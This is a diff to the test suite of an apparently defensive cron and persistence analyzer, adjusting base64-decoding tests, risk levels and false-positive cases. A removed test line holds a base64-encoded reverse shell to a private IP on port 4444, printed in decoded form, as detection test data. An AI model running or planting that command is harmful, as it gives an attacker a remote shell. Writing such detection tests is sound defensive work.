@@ -59,11 +59,11 @@ def test_extract_and_decode_base64():
     assert raw5 == "ZWNobyAnbWFsaWNpb3VzJyE="
     assert dec5 == "echo 'malicious'!"
 
-    # Standalone high-length base64
-    cmd6 = "eval YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE="
+    # Standalone base64 token without a decoder command (e.g. HTTP Basic Auth) is not decoded
+    cmd6 = 'curl -H "Authorization: Basic dXNlcjpwYXNzMTIzNDU2Nzg=" https://api.example.com/health'
     raw6, dec6 = extract_and_decode_base64(cmd6)
-    assert raw6 == "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE="
-    assert dec6 == "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+    assert raw6 is None
+    assert dec6 is None
 
     # Normal command without base64
     raw_none, dec_none = extract_and_decode_base64("/usr/bin/find /tmp -type f -delete")
@@ -158,7 +158,7 @@ def test_cron_d_reboot_and_tmp_execution(tmp_path: Path):
     assert "EXEC_FROM_TMP_OR_DEV_SHM" in f_tmp.details["flags"]
     assert "HIDDEN_PATH_EXECUTION" in f_tmp.details["flags"]
     assert "CRON_SCHEDULE_HIGH_FREQUENCY" in f_tmp.details["flags"]
-    assert f_tmp.risk_level == RiskLevel.HIGH
+    assert f_tmp.risk_level == RiskLevel.CRITICAL
 
 
 def test_user_crontab_reverse_shell(tmp_path: Path):
@@ -501,3 +501,64 @@ def test_empty_or_nonexistent_crontabs(tmp_path: Path):
     )
     findings = analyze_cron(target)
     assert findings == []
+
+
+def test_cron_script_comments_do_not_trigger_alerts(tmp_path: Path):
+    """Comments mentioning /home/ or /tmp/ in /etc/cron.daily/* scripts must be ignored."""
+    script = tmp_path / "cleanup"
+    script.write_text(
+        "#!/bin/sh\n"
+        "# Never write backups to /home/admin/tmp or /tmp/scratch\n"
+        "/usr/sbin/logrotate /etc/logrotate.conf\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(virtual_paths={"/etc/cron.daily/cleanup": str(script)})
+    findings = analyze_cron(target)
+    assert len(findings) == 1
+    assert findings[0].risk_level == RiskLevel.INFO
+    assert "SYSTEM_CRON_POINTS_TO_USER_HOME" not in findings[0].details["flags"]
+    assert "EXEC_FROM_TMP_OR_DEV_SHM" not in findings[0].details["flags"]
+
+
+def test_cron_comment_only_placeholder_ignored(tmp_path: Path):
+    """Comment-only .placeholder files in /etc/cron.* must not emit HIGH hidden-path findings."""
+    placeholder = tmp_path / ".placeholder"
+    placeholder.write_text(
+        "# DO NOT EDIT OR REMOVE\n# This file is a simple placeholder\n"
+    )
+    target = AnalysisTarget(
+        virtual_paths={"/etc/cron.daily/.placeholder": str(placeholder)}
+    )
+    assert analyze_cron(target) == []
+
+
+def test_userless_multiword_crontab_preserves_command_and_root_user(tmp_path: Path):
+    """Standalone userless crontab lines with multi-word commands must not treat interpreter path as user."""
+    cron_dump = tmp_path / "crontab"
+    cron_dump.write_text(
+        "*/5 * * * * /usr/bin/python3 /tmp/beacon.py\n"
+        "@reboot /usr/bin/python3 /tmp/startup.py\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(virtual_paths={"/etc/crontab": str(cron_dump)})
+    findings = analyze_cron(target)
+    assert len(findings) == 2
+    assert findings[0].details["user"] == "root"
+    assert findings[0].details["command"] == "/usr/bin/python3 /tmp/beacon.py"
+    assert findings[1].details["user"] == "root"
+    assert findings[1].details["command"] == "/usr/bin/python3 /tmp/startup.py"
+
+
+def test_system_cron_tmp_log_redirect_and_find_cleanup_stay_info(tmp_path: Path):
+    """System cron redirecting logs to /tmp or running find /tmp cleanup must score INFO, not CRITICAL."""
+    cron_file = tmp_path / "crontab"
+    cron_file.write_text(
+        "0 2 * * * root /usr/local/bin/backup.sh > /tmp/backup.log 2>&1\n"
+        "0 3 * * * root /usr/bin/find /tmp -type f -delete\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(virtual_paths={"/etc/crontab": str(cron_file)})
+    findings = analyze_cron(target)
+    assert len(findings) == 2
+    assert all(f.risk_level == RiskLevel.INFO for f in findings)
+    assert all("EXEC_FROM_TMP_OR_DEV_SHM" not in f.details["flags"] for f in findings)
